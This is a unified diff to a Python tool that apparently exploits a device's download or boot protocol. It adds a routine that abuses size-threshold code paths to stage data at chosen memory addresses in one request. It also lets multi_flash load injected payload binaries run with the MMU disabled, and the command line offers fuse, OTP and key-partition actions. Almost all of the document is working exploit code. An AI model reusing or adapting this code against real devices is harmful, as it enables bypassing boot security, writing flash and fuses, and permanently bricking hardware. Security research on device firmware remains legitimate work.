@@ -321,6 +321,48 @@ class Session:
             print("[hook2] device reset -> trigger attempted")
             return 0
 
+    def write_matched(self, cursor, addr, data, block=0x80000):
+        """Stage data as N stored blocks in ONE request.
+
+        Two independent knobs (from the ring-entry analysis):
+
+          * 102/6 declared size -> copy length ([0xf4ef2c54]) AND the 32 MiB
+            slot-threshold branch.  Declaring >= 32 MiB takes the "big"
+            (non-slot) path, which fixes the source pointer to 0x880010000 and
+            works; the "< 32 MiB" slot-allocator path hangs on this device.
+          * 102/7 args[1] -> budget source (entry+0x3c).  ceil(args[1]/1 MiB)
+            blocks are decoded.
+
+        So we declare BIG_BEGIN (33 MiB) for the path, stream 33 MiB (the N
+        blocks + zero padding), and pass budget = N * 1 MiB as args[1].
+        """
+        target = addr - OUT_BASE
+        if target < cursor:
+            raise RuntimeError("writes must be ascending")
+        if target > cursor:
+            self.cmd(100, 5, (8,))
+            self.walk(target - cursor)
+        pieces = [data[i:i + block] for i in range(0, len(data), block)]
+        stream = b"".join(struct.pack("<I", len(p) | 0x80000000) + p for p in pieces)
+        budget = len(pieces) << 20
+        if budget < len(stream):
+            budget = ((len(stream) + 0xFFFFF) // 0x100000) << 20
+        if budget >= 0x1E00001:
+            raise ValueError(f"budget {budget:#x} >= 30 MiB budget guard")
+        declared = BIG_BEGIN            # 33 MiB -> exceeds the 32 MiB slot threshold
+        print(f"[matched] {len(pieces)} blocks, stream {len(stream):#x}, "
+              f"declare {declared:#x} (budget {budget >> 20})", flush=True)
+        self.cmd(100, 5, (BIG_BLOCK,))
+        self.cmd(102, 6, (declared,), timeout=60000)
+        sent = 0
+        while sent < declared:
+            chunk = bytes(stream[sent:sent + 0x100000]).ljust(0x100000, b"\0")
+            self.d.out(chunk, timeout=60000)
+            self.d.inp(8, timeout=60000)
+            sent += 0x100000
+        self.cmd(102, 7, (0, budget, 0, self.invoke[0], self.invoke[1], 0), timeout=60000)
+        return target + len(data)
+
     def write_bulk(self, cursor, addr, data, chunk=0x80000):
         """Stage up to ~30 MB in ONE transfer using a stream of stored blocks."""
         target = addr - OUT_BASE
@@ -643,7 +685,7 @@ class Session:
             print("[bulk] device reset -> bulk flash attempted")
             return 0
 
-    def multi_flash(self, specs, table_addr=0xC5200000, img_base=0xC5300000, dry=False):
+    def multi_flash(self, specs, table_addr=0xC5200000, img_base=0xC5300000, dry=False, matched=False, writeonly=False, scale=False):
         """Flash several (path, sector) images, then read back and compare.
 
         Images are staged contiguously from img_base; a table of chunk
@@ -677,7 +719,14 @@ class Session:
         loader_addr = 0xE0001000
         ctx_addr = 0xE0000000
         stack_addr = 0xE0100000
-        payload = open("payload_stagechk.bin" if dry else "payload_multiflash.bin", "rb").read()
+        if scale:
+            payload = open("payload_scalechk.bin", "rb").read()
+        elif dry:
+            payload = open("payload_stagechk.bin", "rb").read()
+        elif writeonly:
+            payload = open("payload_writeonly.bin", "rb").read()
+        else:
+            payload = open("payload_multiflash.bin", "rb").read()
         ctx = bytearray(0x110)
         for o, v in ((0xF0, loader_addr), (0xF8, stack_addr),
                      (0x100, MMU_DISABLE), (0x108, SPSR_EL1H_MASKED)):
@@ -687,12 +736,15 @@ class Session:
         cur = 0
         cur = self.write_mem(cur, table_addr, bytes(tbl))
         staged = b"".join(chunk for _, chunk in blobs)
-        off = 0
-        while off < len(staged):
-            piece = staged[off:off + 0xFF000]
-            print(f"[multi] stage {len(piece):#x} bytes at {img_base + off:#x}", flush=True)
-            cur = self.write_mem(cur, img_base + off, piece)
-            off += len(piece)
+        if matched:
+            cur = self.write_matched(cur, img_base, staged)
+        else:
+            off = 0
+            while off < len(staged):
+                piece = staged[off:off + 0xFF000]
+                print(f"[multi] stage {len(piece):#x} bytes at {img_base + off:#x}", flush=True)
+                cur = self.write_mem(cur, img_base + off, piece)
+                off += len(piece)
         cur = self.write_mem(cur, ctx_addr, head)
         self.write_mem(cur, REPLY_PTR, struct.pack("<Q", ctx_addr)[:6])
         self.reset_cursor()
@@ -1148,7 +1200,7 @@ def open_session(trace, attempts=12, delay=5):
 
 def main():
     ap = argparse.ArgumentParser()
-    ap.add_argument("action", choices=["probe", "read", "scratch", "selftest", "close", "clearflag", "dumpparam", "setparam", "calltest", "dumppit", "otpread", "paramviax4", "checkstage", "blocktest", "loader", "mmu", "v3", "blswrite", "multiflash", "stagecheck", "stagebig", "stagehigh", "hook2test", "bulkflash", "flashwrite", "fuse", "memtest", "flashup", "boot"])
+    ap.add_argument("action", choices=["probe", "read", "scratch", "selftest", "close", "clearflag", "dumpparam", "setparam", "calltest", "dumppit", "otpread", "paramviax4", "checkstage", "blocktest", "loader", "mmu", "v3", "blswrite", "multiflash", "stagecheck", "stagebig", "stagehigh", "hook2test", "bulkmatched", "matchedstage", "scalestage", "bulkflash", "flashwrite", "fuse", "memtest", "flashup", "boot"])
     ap.add_argument("args", nargs="*")
     ap.add_argument("--scratch-part", default="UL_KEYS")
     ap.add_argument("--yes", action="store_true")
@@ -1189,6 +1241,18 @@ def main():
     if a.action == "bulkflash":
         specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
         return s.bulk_flash(specs)
+
+    if a.action == "bulkmatched":
+        specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
+        return s.multi_flash(specs, matched=True, writeonly=True)
+
+    if a.action == "scalestage":
+        specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
+        return s.multi_flash(specs, matched=True, scale=True)
+
+    if a.action == "matchedstage":
+        specs = [(a.args[i], int(a.args[i + 1], 0)) for i in range(0, len(a.args), 2)]
+        return s.multi_flash(specs, matched=True, dry=True)
 
     if a.action == "hook2test":
         return s.hook2test()
